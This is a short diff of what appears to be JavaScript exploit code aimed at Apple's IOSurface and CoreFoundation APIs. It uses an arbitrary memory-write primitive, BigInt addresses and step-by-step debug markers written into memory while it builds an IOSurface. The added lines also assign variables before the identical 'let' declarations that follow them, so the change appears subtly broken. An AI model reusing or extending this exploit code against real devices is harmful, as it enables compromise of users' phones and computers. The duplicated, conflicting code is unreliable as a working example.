@@ -953,6 +953,13 @@
     let cf_number = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(size));
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3031620000n); // "CPM1b\0\0" — after cf_number
     res = CFDictionarySetValue(dict, kIOSurfaceAllocSize, cf_number);
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031630000n); // "CPM1c\0\0" — after SetValue 1
+    cfstring = create_cfstring(get_cstring("PurpleGfxMem"));
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031640000n); // "CPM1d\0\0" — after create_cfstring
+    res = CFDictionarySetValue(dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), cfstring);
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031650000n); // "CPM1e\0\0" — after SetValue 2
+    surface = IOSurfaceCreate(dict);
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031660000n); // "CPM1f\0\0" — after IOSurfaceCreate
     let cfstring = create_cfstring(get_cstring("PurpleGfxMem"));
     res = CFDictionarySetValue(dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), cfstring);
     let surface = IOSurfaceCreate(dict);
